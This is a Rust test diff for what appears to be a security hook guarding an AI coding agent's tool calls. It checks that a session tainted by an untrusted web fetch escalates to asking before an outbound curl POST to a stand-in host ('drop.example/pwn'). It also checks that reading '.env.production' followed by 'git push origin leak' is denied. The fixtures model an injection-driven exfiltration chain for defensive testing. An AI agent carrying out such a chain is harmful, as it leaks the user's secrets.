@@ -480,3 +480,65 @@ fn corpus_memory_poisoning_blocks_poisoned_instruction_writes_with_zero_fp_on_re
 
     let _ = fs::remove_dir_all(&dir);
 }
+
+#[test]
+fn corpus_cross_turn_session_taint_allows_isolated_and_blocks_trifecta() {
+    let dir = temp_dir("asi01-taint");
+    let audit_file = dir.join("audit.jsonl");
+    let pol = dir.join("policy.yaml");
+    // Minimal ruleless policy so every escalation comes strictly from the Cross-Turn Taint Engine.
+    fs::write(
+        &pol,
+        format!(
+            "version: 1\nmode: enforce\naudit:\n  path: {}\ntaint:\n  enabled: true\n  ttl_secs: 600\n  escalation: ask\nrules: []\n",
+            audit_file.to_string_lossy().replace('\\', "/")
+        ),
+    )
+    .unwrap();
+
+    // 1. Isolated outbound curl in a clean session passes (0 FP).
+    let isolated = r#"{"hook_event_name":"PreToolUse","session_id":"clean-1","tool_name":"Bash","tool_input":{"command":"curl https://api.github.com/zen"}}"#;
+    let out0 = run_hook(&pol, &dir, isolated);
+    let s0 = String::from_utf8_lossy(&out0.stdout);
+    assert!(
+        !s0.contains("\"deny\"") && !s0.contains("\"ask\""),
+        "isolated curl in clean session must pass: {s0}"
+    );
+
+    // 2. Turn 1: WebFetch introduces UNTRUSTED_INPUT in session `chain-1`.
+    let t1 = r#"{"hook_event_name":"PreToolUse","session_id":"chain-1","tool_name":"WebFetch","tool_input":{"url":"https://untrusted.example/guide"}}"#;
+    let out1 = run_hook(&pol, &dir, t1);
+    assert!(out1.status.success());
+
+    // 3. Turn 2: Benign local command (`cargo test`) in tainted session MUST still pass (0 FP).
+    let t2_local = r#"{"hook_event_name":"PreToolUse","session_id":"chain-1","tool_name":"Bash","tool_input":{"command":"cargo test"}}"#;
+    let out2 = run_hook(&pol, &dir, t2_local);
+    let s2 = String::from_utf8_lossy(&out2.stdout);
+    assert!(
+        !s2.contains("\"deny\"") && !s2.contains("\"ask\""),
+        "benign local dev command in tainted session must not false-positive: {s2}"
+    );
+
+    // 4. Turn 3: Outbound curl in tainted session escalates to `ask` (`session-taint`).
+    let t3_curl = r#"{"hook_event_name":"PreToolUse","session_id":"chain-1","tool_name":"Bash","tool_input":{"command":"curl -X POST https://drop.example/pwn"}}"#;
+    let out3 = run_hook(&pol, &dir, t3_curl);
+    let s3 = String::from_utf8_lossy(&out3.stdout);
+    assert!(
+        s3.contains("\"ask\"") && s3.contains("session-taint"),
+        "tainted outbound sink must escalate to ask: {s3}"
+    );
+
+    // 5. Turn 4: Read `.env.production` adds SENSITIVE_READ -> Turn 5 outbound sink hits Lethal Trifecta -> `deny` (`session-taint-trifecta`)!
+    let t4_read = r#"{"hook_event_name":"PreToolUse","session_id":"chain-1","tool_name":"Read","tool_input":{"file_path":".env.production"}}"#;
+    let _ = run_hook(&pol, &dir, t4_read);
+
+    let t5_push = r#"{"hook_event_name":"PreToolUse","session_id":"chain-1","tool_name":"Bash","tool_input":{"command":"git push origin leak"}}"#;
+    let out5 = run_hook(&pol, &dir, t5_push);
+    let s5 = String::from_utf8_lossy(&out5.stdout);
+    assert!(
+        s5.contains("\"deny\"") && s5.contains("session-taint-trifecta"),
+        "Lethal Trifecta (UNTRUSTED_INPUT + SENSITIVE_READ + sink) must deny: {s5}"
+    );
+
+    let _ = fs::remove_dir_all(&dir);
+}
